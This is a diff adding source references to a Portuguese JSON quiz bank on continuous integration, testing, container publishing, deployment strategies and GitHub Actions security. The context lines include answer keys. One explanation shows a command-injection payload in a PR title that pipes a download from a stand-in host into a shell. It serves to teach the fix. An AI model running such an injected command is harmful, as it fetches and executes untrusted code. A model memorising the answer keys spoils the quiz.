@@ -16,6 +16,7 @@
       ],
       "answerIndex": 0,
       "explanation": "Antes, cada um fazia a sua parte e tudo se juntava no fim, com muitos erros de uma vez. Na integração contínua, cada pedaço pequeno entra logo, pelo menos uma vez por dia, e passa por testes automáticos.",
+      "reference": { "title": "Como praticar a integração contínua", "by": "DORA", "url": "https://dora.dev/capabilities/continuous-integration/#how-to-implement-ci" },
       "week": 1
     },
     {
@@ -33,6 +34,7 @@
       ],
       "answerIndex": 2,
       "explanation": "O defeito pode estar em qualquer mudança do mês, ou no encontro de duas delas. Quando se junta um pedaço por vez, o culpado quase sempre é o **último** pedaço.",
+      "reference": { "title": "Integração contínua", "by": "Martin Fowler", "url": "https://martinfowler.com/articles/continuousIntegration.html" },
       "week": 1
     },
     {
@@ -51,6 +53,7 @@
       ],
       "answerIndices": [0, 3],
       "explanation": "O `on` diz **quando** começar, como em um push. Cada job tem um `runs-on`, a **máquina**, e uma lista de passos. Quem vê o código e quem recebe e-mail são ajustes do GitHub, fora desse arquivo.",
+      "reference": { "title": "As partes de um workflow", "by": "GitHub", "url": "https://docs.github.com/pt/actions/concepts/workflows-and-actions/workflows#workflow-basics" },
       "week": 1
     },
     {
@@ -73,6 +76,7 @@
       ],
       "answerIndex": 1,
       "explanation": "O workflow mora no repositório, mas roda em **outra máquina**, que começa sem os seus arquivos. Falta um passo antes: `uses: actions/checkout@v7`, que traz o código.",
+      "reference": { "title": "Um workflow explicado linha a linha", "by": "GitHub", "url": "https://docs.github.com/pt/actions/tutorials/create-an-example-workflow#entender-o-arquivo-de-fluxo-de-trabalho" },
       "week": 1
     },
     {
@@ -90,6 +94,7 @@
       ],
       "answerIndex": 3,
       "explanation": "Os passos rodam em ordem, e um que falha derruba o job. O commit continua no repositório, com um X vermelho ao lado. Quem conserta é você, com outro commit.",
+      "reference": { "title": "Condições para uma etapa rodar", "by": "GitHub", "url": "https://docs.github.com/pt/actions/reference/workflows-and-actions/expressions#status-check-functions" },
       "week": 1
     },
     {
@@ -114,6 +119,7 @@
       ],
       "answerIndex": 3,
       "explanation": "A I é falsa: o certo verde diz só que **os passos escritos** passaram. A II é verdadeira. Se ninguém escreveu um teste para o desconto, um desconto errado passa com o certo verde.",
+      "reference": { "title": "Os sete princípios do teste", "by": "ISTQB", "url": "https://istqb.org/wp-content/uploads/2024/11/ISTQB_CTFL_Syllabus_v4.0.1.pdf#page=17" },
       "week": 1
     },
     {
@@ -131,6 +137,7 @@
       ],
       "answerIndex": 2,
       "explanation": "É a mesma ideia: cada job ganha uma **máquina limpa**, que some no fim. O que precisa ficar tem de sair de lá: a imagem vai para um registro, e os arquivos, para um artefato.",
+      "reference": { "title": "O que é um runner", "by": "GitHub", "url": "https://docs.github.com/pt/actions/get-started/understand-github-actions#runners" },
       "week": 1
     },
     {
@@ -148,6 +155,7 @@
       ],
       "answerIndex": 0,
       "explanation": "**Zero** quer dizer que deu certo, e outro número, que deu errado. Por isso um programa pode escrever \"erro\" na tela e o passo passar, se ele sair com zero. No terminal, `echo $?` mostra o código do último comando.",
+      "reference": { "title": "Os códigos de saída no GitHub Actions", "by": "GitHub", "url": "https://docs.github.com/pt/actions/how-tos/create-and-publish-actions/set-exit-codes#about-exit-codes" },
       "week": 1
     },
     {
@@ -165,6 +173,7 @@
       ],
       "answerIndex": 2,
       "explanation": "Primeiro você **prepara** os dados e o resultado esperado. Depois **executa** a função. Por fim, **confere** se os dois são iguais. Em inglês, essa ordem se chama *arrange, act, assert*.",
+      "reference": { "title": "Organizar, agir e afirmar", "by": "Microsoft", "url": "https://learn.microsoft.com/pt-br/dotnet/core/testing/unit-testing-best-practices#arrange-your-tests" },
       "week": 2
     },
     {
@@ -187,6 +196,7 @@
       ],
       "answerIndex": 1,
       "explanation": "O pytest troca cada parte pelo valor dela: `preco_final(200, 10)` virou `220`. O teste esperava `180`. A função **somou** o desconto, em vez de tirar.",
+      "reference": { "title": "O que o pytest mostra quando o assert falha", "by": "pytest", "url": "https://docs.pytest.org/en/stable/how-to/assert.html#assert-with-the-assert-statement" },
       "week": 2
     },
     {
@@ -204,6 +214,7 @@
       ],
       "answerIndex": 0,
       "explanation": "A cobertura diz que linhas **foram executadas** nos testes. Ela não diz se o resultado foi conferido, nem se os valores difíceis foram usados. Pouca cobertura é mau sinal; muita não é garantia.",
+      "reference": { "title": "O que a cobertura de linhas não garante", "by": "ISTQB", "url": "https://istqb.org/wp-content/uploads/2024/11/ISTQB_CTFL_Syllabus_v4.0.1.pdf#page=42" },
       "week": 2
     },
     {
@@ -222,6 +233,7 @@
       ],
       "answerIndices": [1, 3],
       "explanation": "O teste de unidade olha uma função só: é **rápido** e aponta a causa. O de ponta a ponta usa o sistema inteiro, como uma pessoa faria. Ele pega erros que o outro não vê, mas é lento e caro de manter. Por isso há muitos do primeiro e poucos do segundo.",
+      "reference": { "title": "A pirâmide de testes na prática", "by": "Martin Fowler", "url": "https://martinfowler.com/articles/practical-test-pyramid.html" },
       "week": 2
     },
     {
@@ -239,6 +251,7 @@
       ],
       "answerIndex": 3,
       "explanation": "A hora atual é um valor que o teste não controla. Se a data entra como **parâmetro**, o teste escolhe uma segunda e uma terça e confere as duas, em qualquer dia.",
+      "reference": { "title": "Trocar a data real por uma controlada no teste", "by": "Microsoft", "url": "https://learn.microsoft.com/pt-br/dotnet/core/testing/unit-testing-best-practices#handle-stub-static-references-with-seams" },
       "week": 2
     },
     {
@@ -256,6 +269,7 @@
       ],
       "answerIndex": 0,
       "explanation": "Sozinho, o X é só um **aviso**. A proteção da branch faz dele uma **trava**: sem o teste verde, o botão de juntar não funciona.",
+      "reference": { "title": "Exigir o CI verde antes do merge", "by": "GitHub", "url": "https://docs.github.com/pt/repositories/configuring-branches-and-merges-in-your-repository/managing-protected-branches/about-protected-branches#require-status-checks-before-merging" },
       "week": 2
     },
     {
@@ -273,6 +287,7 @@
       ],
       "answerIndex": 2,
       "explanation": "O log, o e-mail e o símbolo **contam** que algo deu errado. A regra **impede** que o erro chegue à `main`. Os dois tipos são úteis, mas a trava vem primeiro.",
+      "reference": { "title": "Prevenir o erro antes que aconteça", "by": "Nielsen Norman Group", "url": "https://www.nngroup.com/articles/ten-usability-heuristics/#toc-5-error-prevention-5", "partial": true },
       "week": 2
     },
     {
@@ -290,6 +305,7 @@
       ],
       "answerIndex": 1,
       "explanation": "Um erro que aparece logo ao ligar é o mais fácil de pegar cedo: basta **ligar uma vez** no CI. As outras opções mexem no cluster, depois que o defeito já chegou lá.",
+      "reference": { "title": "Testar a imagem antes de publicar", "by": "Docker", "url": "https://docs.docker.com/build/ci/github-actions/test-before-push/", "partial": true },
       "week": 2
     },
     {
@@ -312,6 +328,7 @@
       ],
       "answerIndex": 3,
       "explanation": "Sem mais nada, os jobs começam **ao mesmo tempo**, e a ordem no arquivo não conta. Com `needs: testes`, o job `imagem` espera, e nem começa se os testes falharem.",
+      "reference": { "title": "Um trabalho que espera outro (needs)", "by": "GitHub", "url": "https://docs.github.com/pt/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idneeds" },
       "week": 3
     },
     {
@@ -329,6 +346,7 @@
       ],
       "answerIndex": 0,
       "explanation": "Sem o **código**, não há `Dockerfile`. Sem **entrar** no registro, o envio é recusado. E só se envia o que já foi **construído**.",
+      "reference": { "title": "Publicar uma imagem pelo GitHub Actions", "by": "GitHub", "url": "https://docs.github.com/pt/actions/tutorials/publish-packages/publish-docker-images#publishing-images-to-github-packages" },
       "week": 3
     },
     {
@@ -346,6 +364,7 @@
       ],
       "answerIndex": 1,
       "explanation": "Cada commit tem um código só dele. Com `loja:4f2a9c1`, você vai direto ao commit. A `latest` e a branch **andam**: amanhã apontam para outra imagem. A data obriga a procurar.",
+      "reference": { "title": "Que tag dar a cada imagem", "by": "AWS", "url": "https://docs.aws.amazon.com/pt_br/AmazonECS/latest/developerguide/container-considerations.html#container-considerations" },
       "week": 3
     },
     {
@@ -363,6 +382,7 @@
       ],
       "answerIndex": 2,
       "explanation": "No registro do GitHub, a imagem enviada começa **privada**. Se ela pode ser vista por todos, mude a visibilidade nas configurações do pacote. Se não pode, o colega precisa de acesso.",
+      "reference": { "title": "Enviar uma imagem para o registro do GitHub", "by": "GitHub", "url": "https://docs.github.com/pt/packages/working-with-a-github-packages-registry/working-with-the-container-registry#pushing-container-images" },
       "week": 3
     },
     {
@@ -380,6 +400,7 @@
       ],
       "answerIndex": 0,
       "explanation": "Ele é um **linter**: lê o texto e avisa, sem construir nada. Por ser rápido, vai no começo do pipeline. Ele reclama, por exemplo, de uma imagem base sem versão.",
+      "reference": { "title": "O que o hadolint verifica", "by": "Hadolint", "url": "https://github.com/hadolint/hadolint#user-content-hadolint---haskell-dockerfile-linter" },
       "week": 3
     },
     {
@@ -404,6 +425,7 @@
       ],
       "answerIndex": 0,
       "explanation": "As duas são verdadeiras, e a II explica a I. Entre um build e outro, uma dependência pode ter mudado. Aí a produção receberia algo que **ninguém testou**. Com a mesma imagem, só a configuração muda.",
+      "reference": { "title": "Montar o pacote uma vez só", "by": "Jez Humble", "url": "https://continuousdelivery.com/implementing/patterns/#the-deployment-pipeline", "partial": true },
       "week": 3
     },
     {
@@ -421,6 +443,7 @@
       ],
       "answerIndex": 3,
       "explanation": "O cache das camadas fica na máquina que construiu. No Actions, ela é **outra a cada vez**. Dá para guardar o cache fora dela, no próprio GitHub ou no registro, e buscar no começo do job.",
+      "reference": { "title": "Onde guardar o cache da montagem", "by": "Docker", "url": "https://docs.docker.com/build/cache/backends/" },
       "week": 3
     },
     {
@@ -438,6 +461,7 @@
       ],
       "answerIndex": 1,
       "explanation": "Quem baixa a imagem pede um nome **exato**. Uma letra a menos e ela não é achada. Por isso é melhor o pipeline escrever a etiqueta no arquivo do que uma pessoa copiar.",
+      "reference": { "title": "Quando a imagem não pode ser baixada", "by": "Kubernetes", "url": "https://kubernetes.io/pt-br/docs/concepts/containers/images/#imagepullbackoff" },
       "week": 3
     },
     {
@@ -455,6 +479,7 @@
       ],
       "answerIndex": 2,
       "explanation": "Nas duas, cada mudança fica **pronta** para ir ao ar. Na entrega contínua, uma pessoa decide quando. Na implantação contínua, se tudo passou, vai sozinha. As duas têm a mesma sigla, CD.",
+      "reference": { "title": "Entrega contínua e implantação contínua", "by": "Martin Fowler", "url": "https://martinfowler.com/bliki/ContinuousDelivery.html" },
       "week": 4
     },
     {
@@ -472,6 +497,7 @@
       ],
       "answerIndex": 1,
       "explanation": "No **azul e verde**, a versão nova liga num ambiente à parte, e todos passam de uma vez. O preço é ter o dobro de servidores por um tempo. Nas outras, ou as duas versões convivem, ou a loja para.",
+      "reference": { "title": "Implantação azul e verde", "by": "Martin Fowler", "url": "https://martinfowler.com/bliki/BlueGreenDeployment.html" },
       "week": 4
     },
     {
@@ -489,6 +515,7 @@
       ],
       "answerIndex": 0,
       "explanation": "O canário existe para isso: errar com **poucos** e desfazer logo. Subir o número só espalharia o erro. Repare que ele depende de medir: sem os números, ninguém saberia.",
+      "reference": { "title": "Lançamento canário", "by": "Martin Fowler", "url": "https://martinfowler.com/bliki/CanaryRelease.html" },
       "week": 4
     },
     {
@@ -506,6 +533,7 @@
       ],
       "answerIndex": 3,
       "explanation": "Aprovar antes é assinar sem ler. No fim, a pessoa tem o que olhar: os testes e a versão nova **funcionando** no ambiente de teste. E ela só é chamada se tudo antes passou.",
+      "reference": { "title": "As etapas da esteira de implantação", "by": "Martin Fowler", "url": "https://martinfowler.com/bliki/DeploymentPipeline.html", "partial": true },
       "week": 4
     },
     {
@@ -524,6 +552,7 @@
       ],
       "answerIndices": [1, 2],
       "explanation": "Voltar é **publicar de novo** a versão que funcionava. Se a imagem dela está guardada e o pipeline aceita qualquer versão, leva um minuto. Construir de novo demora e pode sair diferente.",
+      "reference": { "title": "Como automatizar a implantação", "by": "DORA", "url": "https://dora.dev/capabilities/deployment-automation/#how-to-implement-deployment-automation" },
       "week": 4
     },
     {
@@ -541,6 +570,7 @@
       ],
       "answerIndex": 0,
       "explanation": "É um **teste fumaça**. Os testes de antes olharam o código; este olha o programa **no lugar dele**, com a rede e as senhas de verdade. Ele é curto, e não substitui os outros.",
+      "reference": { "title": "Testar logo depois de implantar", "by": "DORA", "url": "https://dora.dev/capabilities/deployment-automation/" },
       "week": 4
     },
     {
@@ -558,6 +588,7 @@
       ],
       "answerIndex": 2,
       "explanation": "O padrão é trocar **aos poucos**: entra um Pod novo, sai um antigo. Por um tempo, as duas versões atendem. Parar e trocar também existe no Deployment, com o nome `Recreate`, mas é preciso pedir.",
+      "reference": { "title": "Como o Deployment troca os Pods", "by": "Kubernetes", "url": "https://kubernetes.io/docs/concepts/workloads/controllers/deployment/#strategy" },
       "week": 4
     },
     {
@@ -575,6 +606,7 @@
       ],
       "answerIndex": 3,
       "explanation": "A imagem traz o **programa**; os dados estão no volume, e ninguém os desfez. A versão antiga procura a coluna e falha. O cuidado comum: primeiro a versão que não usa a coluna, e só bem depois apagar.",
+      "reference": { "title": "Mudar o banco sem parar o sistema", "by": "DORA", "url": "https://dora.dev/capabilities/database-change-management/#zero-downtime-database-changes", "partial": true },
       "week": 4
     },
     {
@@ -592,6 +624,7 @@
       ],
       "answerIndex": 1,
       "explanation": "O commit antigo ainda está lá, e qualquer um que veja o repositório pode abri-lo. Conte a senha como vazada: **troque** por outra. A nova vai para os segredos do repositório, nunca para o código.",
+      "reference": { "title": "O que fazer com dados vazados no repositório", "by": "GitHub", "url": "https://docs.github.com/pt/code-security/tutorials/secure-your-organization/prevent-data-leaks#mitigate-data-leaks" },
       "week": 5
     },
     {
@@ -609,6 +642,7 @@
       ],
       "answerIndex": 0,
       "explanation": "Em base64, o texto é **outro**, e o GitHub não o reconhece. Foi o que aconteceu com quem usava a action `changed-files`, em março de 2025. Se o repositório é público, o log também é.",
+      "reference": { "title": "Usar segredos nos workflows com cuidado", "by": "GitHub", "url": "https://docs.github.com/pt/actions/reference/security/secure-use#use-secrets-for-sensitive-information" },
       "week": 5
     },
     {
@@ -626,6 +660,7 @@
       ],
       "answerIndex": 3,
       "explanation": "Alguém já pode ter copiado. Só a **troca** faz a chave antiga parar de valer. Depois, apague o log e descubra como ela foi parar lá.",
+      "reference": { "title": "Tirar um segredo de um repositório", "by": "GitHub", "url": "https://docs.github.com/pt/authentication/keeping-your-account-and-data-secure/removing-sensitive-data-from-a-repository#about-removing-sensitive-data-from-a-repository" },
       "week": 5
     },
     {
@@ -643,6 +678,7 @@
       ],
       "answerIndex": 2,
       "explanation": "A etiqueta é um nome que **pode mudar de lugar**. No ataque à `changed-files`, as etiquetas passaram a apontar para um código malicioso. Quem usava o código completo do commit ficou protegido.",
+      "reference": { "title": "Cuidado com actions de terceiros", "by": "GitHub", "url": "https://docs.github.com/pt/actions/reference/security/secure-use#using-third-party-actions" },
       "week": 5
     },
     {
@@ -665,6 +701,7 @@
       ],
       "answerIndex": 1,
       "explanation": "O GitHub cola o título **dentro do comando**, antes de rodar. Um título como `\"; curl site-ruim | sh; \"` vira comando. O conserto: pôr o título numa variável, em `env:`, e usar `\"$TITULO\"`.",
+      "reference": { "title": "Injeção de comando em um workflow", "by": "GitHub", "url": "https://docs.github.com/pt/actions/concepts/security/script-injections#example-of-a-script-injection-attack" },
       "week": 5
     },
     {
@@ -683,6 +720,7 @@
       ],
       "answerIndices": [0, 3],
       "explanation": "Se uma ferramenta do job for invadida, ela alcança **o que o job alcança**. Sem segredo e sem escrita, há pouco a roubar. É a ideia do menor privilégio: dar só o que a tarefa pede.",
+      "reference": { "title": "Usar segredos nos workflows com cuidado", "by": "GitHub", "url": "https://docs.github.com/pt/actions/reference/security/secure-use#use-secrets-for-sensitive-information" },
       "week": 5
     },
     {
@@ -700,6 +738,7 @@
       ],
       "answerIndex": 3,
       "explanation": "Base64 é só **outro jeito de escrever**, e um comando desfaz. Por isso o Secret depende de quem pode ler no cluster, e o log do workflow precisa ser tratado como vazado.",
+      "reference": { "title": "Base64 não esconde nada", "by": "IETF", "url": "https://datatracker.ietf.org/doc/html/rfc4648#section-12" },
       "week": 5
     },
     {
@@ -717,6 +756,7 @@
       ],
       "answerIndex": 0,
       "explanation": "O `root` pode tudo, e um erro com ele alcança tudo. Com o token do workflow é igual: `permissions: contents: read` no alto do arquivo, e mais acesso só no job que precisa.",
+      "reference": { "title": "Usar o GITHUB_TOKEN com pouca permissão", "by": "GitHub", "url": "https://docs.github.com/pt/actions/tutorials/authenticate-with-github_token#using-the-github_token-in-a-workflow" },
       "week": 5
     }
   ],
